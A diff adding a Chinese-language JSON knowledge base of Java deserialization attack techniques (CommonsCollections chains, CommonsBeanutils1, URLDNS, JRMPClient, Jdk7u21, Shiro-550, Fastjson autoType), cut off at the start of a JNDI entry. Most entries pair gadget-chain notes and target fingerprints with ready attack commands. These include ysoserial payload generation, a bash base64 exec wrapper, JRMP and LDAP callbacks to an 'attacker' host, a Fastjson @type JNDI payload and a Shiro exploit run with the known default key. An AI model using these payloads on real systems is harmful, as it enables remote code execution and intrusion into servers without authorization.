@@ -1,0 +1,1398 @@
+[
+ {
+  "id": "tech:java-deser-cc1",
+  "title": "Java 反序列化 CC1：AnnotationInvocationHandler + LazyMap/TransformedMap",
+  "summary": "CommonsCollections1 链基于 commons-collections 3.x：反序列化 AnnotationInvocationHandler 时触发 LazyMap 或 TransformedMap 的 transform，经 ChainedTransformer/InvokerTransformer 反射调用 Runtime.exec。通常要求 CC 3.0–3.2.1 与 JDK 8u71 之前版本；8u71 改写该入口后失效。",
+  "keywords": [
+   "CC1",
+   "CommonsCollections1",
+   "AnnotationInvocationHandler",
+   "LazyMap",
+   "TransformedMap",
+   "ChainedTransformer",
+   "InvokerTransformer",
+   "Runtime.exec",
+   "commons-collections 3.1",
+   "JDK 8u71",
+   "ysoserial",
+   "Java 反序列化",
+   "POP chain",
+   "readObject"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-collections 3.0–3.2.1",
+   "目标 JDK 为 8u71 之前（如 8u65/7u）",
+   "异常栈含 AnnotationInvocationHandler、LazyMap、ChainedTransformer",
+   "ysoserial CommonsCollections1 可生成并触发"
+  ],
+  "excerpt": "先确认 CC 3.x 与旧 JDK；用 ysoserial CommonsCollections1 生成并 base64。链：ObjectInputStream.readObject → AnnotationInvocationHandler.readObject → LazyMap.get（或 TransformedMap）→ ChainedTransformer → InvokerTransformer → Runtime.exec。JDK 8u71+ 此入口失效，改试 CC5/CC6/CC7。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsCollections1 \"id\" | base64 -w0",
+   "mvn dependency:tree | grep -i commons-collections"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-collections",
+   "ysoserial"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "Freebuf CC1 两条分支解析",
+    "url": "https://www.freebuf.com/articles/web/516440.html"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-cc2",
+  "title": "Java 反序列化 CC2：PriorityQueue + TransformingComparator + TemplatesImpl",
+  "summary": "CC2 使用 commons-collections4 的 PriorityQueue.readObject 触发 TransformingComparator.compare，再经 InvokerTransformer 调用 TemplatesImpl.newTransformer，执行 _bytecodes 中的恶意字节码；不依赖 AnnotationInvocationHandler，适合 JDK 8+ 场景。",
+  "keywords": [
+   "CC2",
+   "CommonsCollections2",
+   "PriorityQueue",
+   "TransformingComparator",
+   "InvokerTransformer",
+   "TemplatesImpl",
+   "newTransformer",
+   "commons-collections4",
+   "ysoserial",
+   "JDK8",
+   "readObject",
+   "gadget chain"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-collections4（org.apache.commons.collections4）",
+   "JDK 8+ 且 CC1/CC3 不可用",
+   "反序列化对象图出现 PriorityQueue 或 TransformingComparator",
+   "目标存在 TemplatesImpl / _bytecodes / yv66vgAA"
+  ],
+  "excerpt": "链：PriorityQueue.readObject → heapify/siftDownUsingComparator → TransformingComparator.compare → InvokerTransformer.transform → TemplatesImpl.newTransformer → 恶意 translet 类。需 CC4.0；用 ysoserial CommonsCollections2。注意 CC4 与 CC3.x 包名不同。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsCollections2 \"id\" | base64 -w0",
+   "mvn dependency:tree | grep -i collections4"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-collections4",
+   "templatesimpl"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "安全客 CC2/CC4 分析",
+    "url": "https://www.anquanke.com/post/id/190472"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-cc3",
+  "title": "Java 反序列化 CC3：AnnotationInvocationHandler + TrAXFilter/TemplatesImpl",
+  "summary": "CC3 以 commons-collections 3.x 的 AnnotationInvocationHandler/LazyMap 为入口，经 ChainedTransformer + InstantiateTransformer 实例化 TrAXFilter，触发 TemplatesImpl.newTransformer 加载 _bytecodes；JDK 8u71 之前有效。",
+  "keywords": [
+   "CC3",
+   "CommonsCollections3",
+   "AnnotationInvocationHandler",
+   "LazyMap",
+   "ChainedTransformer",
+   "InstantiateTransformer",
+   "TrAXFilter",
+   "TemplatesImpl",
+   "newTransformer",
+   "commons-collections 3.x",
+   "JDK 8u71",
+   "ysoserial"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-collections 3.0–3.2.1",
+   "目标 JDK 8u71 之前",
+   "异常栈出现 TrAXFilter、InstantiateTransformer、TemplatesImpl",
+   "需要绕过 Runtime.exec 时用 TemplatesImpl 字节码执行"
+  ],
+  "excerpt": "链：AnnotationInvocationHandler/LazyMap → ChainedTransformer(ConstantTransformer(TrAXFilter.class), InstantiateTransformer(TemplatesImpl)) → TrAXFilter 构造 → TemplatesImpl.newTransformer → 恶意 translet 类。JDK 8u71+ 换 CC2/CC4，或 CC6/CC7。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsCollections3 \"id\" | base64 -w0",
+   "java --add-opens java.xml/com.sun.org.apache.xalan.internal.xsltc.trax=ALL-UNNAMED -jar ysoserial.jar CommonsCollections3 \"id\""
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-collections",
+   "templatesimpl"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "Freebuf CC3-CC7 构建",
+    "url": "https://www.freebuf.com/articles/vuls/459537.html"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-cc4",
+  "title": "Java 反序列化 CC4：PriorityQueue + ChainedTransformer + TrAXFilter",
+  "summary": "CC4 是 commons-collections4 的 PriorityQueue 版 TemplatesImpl 链：TransformingComparator.compare 触发 ChainedTransformer(ConstantTransformer(TrAXFilter.class)+InstantiateTransformer)，实例化 TrAXFilter 并调用 TemplatesImpl.newTransformer；JDK 8+。",
+  "keywords": [
+   "CC4",
+   "CommonsCollections4",
+   "PriorityQueue",
+   "TransformingComparator",
+   "ChainedTransformer",
+   "InstantiateTransformer",
+   "TrAXFilter",
+   "TemplatesImpl",
+   "commons-collections4",
+   "ysoserial"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-collections4 4.0",
+   "JDK 8+，CC2 不可用或需要 InstantiateTransformer 路径",
+   "对象图含 PriorityQueue、TrAXFilter、TemplatesImpl",
+   "需要执行 _bytecodes 字节码"
+  ],
+  "excerpt": "链：PriorityQueue.readObject → TransformingComparator.compare → ChainedTransformer → InstantiateTransformer → TrAXFilter(构造) → TemplatesImpl.newTransformer → 恶意 translet。与 CC2 的区别是桥接用 InstantiateTransformer/TrAXFilter；用 ysoserial CommonsCollections4。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsCollections4 \"id\" | base64 -w0",
+   "mvn dependency:tree | grep -i collections4"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-collections4",
+   "templatesimpl"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "安全客 CC2/CC4 分析",
+    "url": "https://www.anquanke.com/post/id/190472"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-cc5",
+  "title": "Java 反序列化 CC5：BadAttributeValueExpException + TiedMapEntry",
+  "summary": "CC5 用 BadAttributeValueExpException.readObject 调用 toString 触发 TiedMapEntry.getValue → LazyMap.get → ChainedTransformer → Runtime.exec；依赖 commons-collections 3.x，JDK 7u80/8+（且 SecurityManager 为 null）通常可用，JDK 7u21 无该 readObject。",
+  "keywords": [
+   "CC5",
+   "CommonsCollections5",
+   "BadAttributeValueExpException",
+   "TiedMapEntry",
+   "LazyMap",
+   "ChainedTransformer",
+   "InvokerTransformer",
+   "Runtime.exec",
+   "commons-collections 3.x",
+   "ysoserial"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-collections 3.0–3.2.1",
+   "目标 JDK 8+（CC1 已被修）",
+   "异常/对象图出现 BadAttributeValueExpException、TiedMapEntry、LazyMap",
+   "目标对 InvokerTransformer 无黑名单",
+   "目标未启用 SecurityManager（或安全管理器为 null）"
+  ],
+  "excerpt": "链：BadAttributeValueExpException.readObject → valObj.toString → TiedMapEntry.toString/getValue → LazyMap.get → ChainedTransformer → InvokerTransformer → Runtime.exec。用 ysoserial CommonsCollections5；需 SecurityManager 为 null（否则非包装类型不会调用 toString）。7u21 没有该 readObject，改用 7u80/8 或 CC6。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsCollections5 \"id\" | base64 -w0",
+   "mvn dependency:tree | grep -i commons-collections"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-collections",
+   "tiedmapentry"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "安全客 CC5-CC7 分析",
+    "url": "https://www.anquanke.com/post/id/190468"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-cc6",
+  "title": "Java 反序列化 CC6：HashSet + TiedMapEntry + LazyMap（通用链）",
+  "summary": "CC6 是目前最常用的 Java 反序列化通用链：HashSet/HashMap.readObject → TiedMapEntry.hashCode → LazyMap.get → ChainedTransformer → InvokerTransformer → Runtime.exec；依赖 commons-collections 3.1–3.2.1，通常不挑 JDK 版本，能绕过 8u71 对 AnnotationInvocationHandler 的修复。",
+  "keywords": [
+   "CC6",
+   "CommonsCollections6",
+   "HashSet",
+   "HashMap",
+   "TiedMapEntry",
+   "LazyMap",
+   "ChainedTransformer",
+   "InvokerTransformer",
+   "Runtime.exec",
+   "commons-collections 3.x",
+   "ysoserial",
+   "readObject",
+   "Java 反序列化"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-collections 3.1–3.2.1",
+   "目标 JDK 8u71+ 或未知版本",
+   "对象图出现 HashSet/HashMap、TiedMapEntry、LazyMap",
+   "需要稳定 RCE 且目标无相关类黑名单"
+  ],
+  "excerpt": "链：HashSet.readObject → HashMap.put → hash → TiedMapEntry.hashCode → getValue → LazyMap.get → ChainedTransformer → InvokerTransformer → Runtime.exec。用 ysoserial CommonsCollections6；Runtime.exec 不支持管道，复杂命令用 bash -c 或 sh -c 包裹。首选优先级：CC6 → CC7 → CC5。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsCollections6 \"id\" | base64 -w0",
+   "java -jar ysoserial.jar CommonsCollections6 \"bash -c {echo,<base64>}|{base64,-d}|bash\" | base64 -w0"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-collections",
+   "tiedmapentry",
+   "ysoserial"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "腾讯云 CC6 分析",
+    "url": "https://cloud.tencent.cn/developer/article/2277481"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-cc7",
+  "title": "Java 反序列化 CC7：Hashtable + LazyMap 哈希碰撞",
+  "summary": "CC7 用 Hashtable.readObject/reconstitutionPut 在哈希碰撞时调用 AbstractMap.equals，进而触发 LazyMap.get → ChainedTransformer → Runtime.exec；不是 TiedMapEntry 链。依赖 commons-collections 3.1–3.2.1，通常不限 JDK，需构造同哈希的两个 LazyMap（如 yy/zZ）。",
+  "keywords": [
+   "CC7",
+   "CommonsCollections7",
+   "Hashtable",
+   "LazyMap",
+   "AbstractMap.equals",
+   "hash collision",
+   "ChainedTransformer",
+   "InvokerTransformer",
+   "ysoserial",
+   "commons-collections 3.x",
+   "Java 反序列化"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-collections 3.1–3.2.1",
+   "CC6 被类黑名单拦截（如禁用 TiedMapEntry）",
+   "对象图出现两个同 hash 的 LazyMap / Hashtable",
+   "JDK 版本不限"
+  ],
+  "excerpt": "链：Hashtable.readObject → reconstitutionPut → AbstractMapDecorator.equals → AbstractMap.equals → LazyMap.get → ChainedTransformer → InvokerTransformer → Runtime.exec。需构造同 hash 的两个 LazyMap（经典 yy/zZ 碰撞），并移除放置过程中产生的键；用 ysoserial CommonsCollections7。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsCollections7 \"id\" | base64 -w0",
+   "mvn dependency:tree | grep -i commons-collections"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-collections",
+   "hashtable"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "长亭 CC7 分析",
+    "url": "https://rivers.chaitin.cn/blog/cqdnpj90lnee0vjd5bl0"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-commonsbeanutils1",
+  "title": "Java 反序列化 CommonsBeanutils1：PriorityQueue + BeanComparator + TemplatesImpl",
+  "summary": "CommonsBeanutils1 利用 PriorityQueue 和 commons-beanutils 的 BeanComparator，在 compare 时通过 PropertyUtils 读取 TemplatesImpl 的 outputProperties getter，进而调用 newTransformer 执行 _bytecodes；常见于带 commons-beanutils 的 Spring/Struts 应用。",
+  "keywords": [
+   "CommonsBeanutils1",
+   "commons-beanutils",
+   "BeanComparator",
+   "PriorityQueue",
+   "TemplatesImpl",
+   "outputProperties",
+   "newTransformer",
+   "ysoserial",
+   "gadget chain",
+   "Java 反序列化"
+  ],
+  "fingerprints": [
+   "classpath 存在 commons-beanutils（常见 1.6.1–1.9.4）",
+   "对象图出现 PriorityQueue / BeanComparator",
+   "目标有 TemplatesImpl 且 getter 会被触发",
+   "CC 链被 InvokerTransformer/AnnotationInvocationHandler 黑名单拦截"
+  ],
+  "excerpt": "链：PriorityQueue.readObject → heapify → BeanComparator.compare → PropertyUtils.getProperty(...,\"outputProperties\") → TemplatesImpl.getOutputProperties → newTransformer → 恶意 translet。用 ysoserial CommonsBeanutils1；依赖 commons-beanutils + collections，版本需匹配。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsBeanutils1 \"id\" | base64 -w0",
+   "mvn dependency:tree | grep -i beanutils"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "commons-beanutils",
+   "templatesimpl"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "hack-skills 链兼容矩阵",
+    "url": "https://raw.githubusercontent.com/yaklang/hack-skills/6fbf0bc8d5c71830d62543a308d8744606c43d7c/skills/deserialization-insecure/JAVA_GADGET_CHAINS.md"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-urldns",
+  "title": "Java 反序列化探测：URLDNS（无依赖 DNS 回连）",
+  "summary": "URLDNS 是仅依赖 JDK 的 Java 反序列化探测链：HashMap 的 URL key 在 readObject 重算 hash 时解析域名，触发 DNS 查询。它不执行命令、不依赖第三方库，适合先确认反序列化入口是否存在与可出网。",
+  "keywords": [
+   "URLDNS",
+   "ysoserial",
+   "Java 反序列化",
+   "DNSLog",
+   "HashMap",
+   "URL.hashCode",
+   "探测",
+   "OOB",
+   "无依赖",
+   "rO0AB"
+  ],
+  "fingerprints": [
+   "接收点会反序列化原始字节流（rO0AB / aced0005）",
+   "目标可出网做 DNS 解析",
+   "发送 URLDNS payload 后 DNSLog 收到目标解析记录",
+   "用随机唯一子域避免缓存"
+  ],
+  "excerpt": "先发 URLDNS 确认入口：java -jar ysoserial.jar URLDNS http://<id>.dnslog.cn；等 DNS 记录。确认后再换 CC/CB 等 RCE 链；URLDNS 不执行命令，不要当最终利用。HashMap 的 URL key 在反序列化时重算哈希会触发域名解析。",
+  "commands": [
+   "java -jar ysoserial.jar URLDNS \"http://<unique>.dnslog.cn\" | base64 -w0",
+   "echo \"<base64>\" | base64 -d | xxd | head"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "urldns",
+   "oob"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-jrmpclient",
+  "title": "Java 反序列化 JRMPClient：UnicastRef 回连 JRMPListener",
+  "summary": "JRMPClient 只依赖 JDK：序列化对象携带 RMI UnicastRef，目标反序列化时会反向连接攻击者的 JRMPListener；监听端再下发第二段 ysoserial gadget。常用来确认反序列化/出网，或在目标 classpath 受限时切换投递方式。",
+  "keywords": [
+   "JRMPClient",
+   "JRMPListener",
+   "ysoserial",
+   "UnicastRef",
+   "RMI",
+   "Java 反序列化",
+   "JNDI",
+   "gadget chain",
+   "回连",
+   "反序列化探测"
+  ],
+  "fingerprints": [
+   "目标反序列化可控数据（rO0AB）",
+   "目标能主动访问攻击者 IP:port",
+   "用 JRMPListener 看到连接/返回结果",
+   "目标 classpath 有第二段 gadget 可用"
+  ],
+  "excerpt": "1) 在攻击机启动监听：java -cp ysoserial.jar ysoserial.exploit.JRMPListener 1099 CommonsCollections6 \"id\"；2) 生成 java -jar ysoserial.jar JRMPClient attacker:1099 | base64 并投递。目标反序列化 UnicastRef 后回连，监听端下发第二段序列化 payload；需目标可出网且可反序列化第二段链。",
+  "commands": [
+   "java -cp ysoserial.jar ysoserial.exploit.JRMPListener 1099 CommonsCollections6 \"id\"",
+   "java -jar ysoserial.jar JRMPClient attacker:1099 | base64 -w0"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "jrmp",
+   "ysoserial"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-jdk7u21",
+  "title": "Java 反序列化 Jdk7u21：JDK 自带的 AnnotationInvocationHandler + TemplatesImpl 链",
+  "summary": "Jdk7u21 是无需第三方库的原生链：利用 HashSet、AnnotationInvocationHandler 与 TemplatesImpl 在 JDK 7u21 及更早版本的反序列化过程中触发字节码执行。JDK 7u25 已修复，只能用于旧 JDK 环境。",
+  "keywords": [
+   "Jdk7u21",
+   "ysoserial",
+   "AnnotationInvocationHandler",
+   "TemplatesImpl",
+   "HashSet",
+   "JDK 7u21",
+   "原生链",
+   "Java 反序列化",
+   "无依赖"
+  ],
+  "fingerprints": [
+   "目标 JDK 为 7u21 或更早版本（7u25+ 已修复）",
+   "classpath 无第三方 gadget 库",
+   "对象图/栈出现 AnnotationInvocationHandler、TemplatesImpl",
+   "ysoserial Jdk7u21 可触发"
+  ],
+  "excerpt": "条件苛刻：JDK ≤ 7u21；不需第三方库。链核心是 AnnotationInvocationHandler 与 TemplatesImpl 在 HashSet 反序列化中的 equals/hashCode 触发；用 java -jar ysoserial.jar Jdk7u21 \"id\" | base64。JDK 7u25+ 改用 CC 链。",
+  "commands": [
+   "java -jar ysoserial.jar Jdk7u21 \"id\" | base64 -w0",
+   "java -version 2>&1 | head -3"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "jdk7u21",
+   "templatesimpl"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "原始 Jdk7u21 分析",
+    "url": "https://gist.github.com/frohoff/24af7913611f8406eaf3"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-templatesimpl",
+  "title": "Java 反序列化字节码承载：TemplatesImpl 与 _bytecodes",
+  "summary": "TemplatesImpl 是 Java 反序列化常见的字节码执行承载器：攻击者把继承 AbstractTranslet 的恶意类放进 _bytecodes，触发 newTransformer()/getOutputProperties() 时 defineTransletClasses 并实例化，执行静态块或构造器。CC2/CC3/CC4/CommonsBeanutils1 等链都复用它。",
+  "keywords": [
+   "TemplatesImpl",
+   "_bytecodes",
+   "_tfactory",
+   "_name",
+   "AbstractTranslet",
+   "newTransformer",
+   "getOutputProperties",
+   "Java 反序列化",
+   "字节码",
+   "ysoserial",
+   "yv66vgAA"
+  ],
+  "fingerprints": [
+   "字段含 _bytecodes/_name/_tfactory",
+   "字节码以 yv66vgAA（CAFEBABE）开头",
+   "异常栈出现 TemplatesImpl/defineTransletClasses",
+   "对象图出现 TemplatesImpl"
+  ],
+  "excerpt": "构造继承 AbstractTranslet 的类→把 class 字节放入 _bytecodes（常以 yv66vgAA 开头），设置 _name/_tfactory 等字段；入口是 newTransformer() 或 getOutputProperties()。Java 16+ 生成 payload 时需加 --add-opens 访问内部包；_bytecodes 不能做混淆过度。",
+  "commands": [
+   "java --add-opens java.xml/com.sun.org.apache.xalan.internal.xsltc.trax=ALL-UNNAMED --add-opens java.xml/com.sun.org.apache.xalan.internal.xsltc.runtime=ALL-UNNAMED -jar ysoserial-all.jar CommonsCollections4 \"id\" | base64 -w0",
+   "grep -a \"yv66vgAA\" payload.ser"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "templatesimpl",
+   "bytecode"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "CC2 TemplatesImpl 说明",
+    "url": "https://cloud.tencent.cn/developer/article/2650765"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-chain-selection",
+  "title": "Java 反序列化链选型：依赖、JDK 与触发类速查",
+  "summary": "选链顺序由 classpath 与 JDK 决定：CC 3.x 选 CC6→CC7→CC5（JDK8+），旧 JDK 选 CC1/CC3；CC4.0 选 CC2/CC4；commons-beanutils 选 CB1；JDK≤7u21 选 Jdk7u21；只有 JDK 用 URLDNS/JRMPClient；Spring/Groovy/Hibernate/ROME/BeanShell/Clojure 视依赖选。",
+  "keywords": [
+   "Java 反序列化",
+   "ysoserial",
+   "gadget 选型",
+   "CommonsCollections",
+   "CommonsBeanutils",
+   "Spring1",
+   "Groovy1",
+   "URLDNS",
+   "JRMPClient",
+   "Jdk7u21",
+   "JDK版本",
+   "classpath",
+   "依赖树",
+   "JEP290"
+  ],
+  "fingerprints": [
+   "错误栈/依赖树暴露 commons-collections、commons-beanutils、spring、groovy、xalan",
+   "拿到 pom.xml / BOOT-INF/lib / MANIFEST.MF 可枚举依赖",
+   "目标 JDK 版本未知时先试 CC6/CC7/URLDNS",
+   "ObjectInputStream/rO0AB 入口已确认"
+  ],
+  "excerpt": "顺序：①URLDNS 探入口；②CC3.x 试 CC6/CC7/CC5；③CC4.0 试 CC2/CC4；④CB1（beanutils）；⑤旧 JDK7u21；⑥Spring1/2、Groovy1、Hibernate、ROME 等按依赖；⑦无第三方仅 URLDNS/JRMPClient。JDK8u71+ 禁 CC1/CC3；JDK7u25+ 禁 Jdk7u21；JEP290 serialFilter 会拦截，需先确认。",
+  "commands": [
+   "java -jar ysoserial.jar",
+   "mvn dependency:tree | grep -Ei \"collections|beanutils|spring|groovy|rome|hibernate\""
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "ysoserial",
+   "selection"
+  ],
+  "source": "https://github.com/frohoff/ysoserial",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "ysoserial",
+    "url": "https://github.com/frohoff/ysoserial"
+   },
+   {
+    "title": "Java gadget 链兼容矩阵",
+    "url": "https://raw.githubusercontent.com/yaklang/hack-skills/6fbf0bc8d5c71830d62543a308d8744606c43d7c/skills/deserialization-insecure/JAVA_GADGET_CHAINS.md"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-shiro-rememberme",
+  "title": "Java 反序列化：Apache Shiro rememberMe（Shiro-550）",
+  "summary": "Shiro ≤1.2.4 默认把 rememberMe 对象序列化后用 AES-CBC 加密写入 Cookie；若默认密钥未改或已泄露，可把 ysoserial 的 CC/Beanutils payload 加密后替换 Cookie 触发 RCE。响应出现 rememberMe=deleteMe 是 Shiro 指纹。",
+  "keywords": [
+   "Shiro",
+   "rememberMe",
+   "Shiro-550",
+   "AES-CBC",
+   "Java 反序列化",
+   "Cookie",
+   "ysoserial",
+   "CommonsBeanutils1",
+   "CommonsCollections6",
+   "默认密钥",
+   "kPH+bIxk5D2deZiIxcaaaA=="
+  ],
+  "fingerprints": [
+   "响应 Set-Cookie 含 rememberMe=deleteMe",
+   "路径/页面出现 Shiro 登录或 rememberMe Cookie",
+   "Cookie 值为 base64 的 AES 密文",
+   "目标 Shiro 版本较旧或默认 key 未换"
+  ],
+  "excerpt": "先看 rememberMe=deleteMe 判断 Shiro；用已知默认 key（如 kPH+bIxk5D2deZiIxcaaaA==，以实际泄漏/版本为准）解密 Cookie；构造 ysoserial CommonsBeanutils1/CommonsCollections6 payload，按 AES-CBC/PKCS7 加密并 base64 放回 rememberMe。加密细节可用 ShiroAttack2 等工具，选链由目标 classpath 决定。",
+  "commands": [
+   "java -jar ysoserial.jar CommonsBeanutils1 \"id\" | base64 -w0",
+   "python3 shiro_attack.py --url http://target --key kPH+bIxk5D2deZiIxcaaaA== --gadget CommonsBeanutils1 --cmd id"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "shiro",
+   "rememberme"
+  ],
+  "source": "https://github.com/apache/shiro",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "Apache Shiro",
+    "url": "https://github.com/apache/shiro"
+   },
+   {
+    "title": "Shiro-550 说明",
+    "url": "https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2016-4437"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-fastjson-autotype",
+  "title": "Fastjson 反序列化：@type、autoType 与 gadget 触发",
+  "summary": "Fastjson 解析不可信 JSON 时，若 autoType 开启或黑名单被版本绕过，@type 可实例化任意类并触发 getter/setter 链：TemplatesImpl 字节码执行、JdbcRowSetImpl 触发 JNDI/LDAP。与原生 Java 序列化（rO0AB）不同，但常作为反序列化入口。",
+  "keywords": [
+   "Fastjson",
+   "@type",
+   "autoType",
+   "TemplatesImpl",
+   "JdbcRowSetImpl",
+   "JNDI",
+   "LDAP",
+   "Java 反序列化",
+   "JSON",
+   "ysoserial",
+   "1.2.24",
+   "1.2.47"
+  ],
+  "fingerprints": [
+   "请求 JSON 含 @type 或 Content-Type application/json",
+   "报错出现 com.alibaba.fastjson / autoType is not support",
+   "回显/外带出现 JdbcRowSetImpl、ldap://、TemplatesImpl",
+   "依赖版本 old fastjson"
+  ],
+  "excerpt": "先探测版本与 autoType 状态：常见触发类 TemplatesImpl（_bytecodes）与 JdbcRowSetImpl（dataSourceName=ldap://... + autoCommit）；不同版本黑名单/autoType 绕过不同（如 1.2.24、1.2.47 等），不要照搬单一 payload。可配合 JNDI 服务或本地 gadget；修复为升级并关闭 autoType。",
+  "commands": [
+   "{\"@type\":\"java.lang.AutoCloseable\",\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker:1389/x\",\"autoCommit\":true}",
+   "{\"@type\":\"com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl\",\"_bytecodes\":[\"...\"],\"_name\":\"x\",\"_tfactory\":{}}"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "fastjson",
+   "jndi"
+  ],
+  "source": "https://github.com/alibaba/fastjson",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "Fastjson",
+    "url": "https://github.com/alibaba/fastjson"
+   },
+   {
+    "title": "Fastjson 反序列化利用",
+    "url": "https://github.com/alibaba/fastjson/wiki"
+   }
+  ]
+ },
+ {
+  "id": "tech:java-deser-jndi-ldap-rmi",
+  "title": "JNDI 注入：LDAP/RMI lookup 到反序列化 RCE",
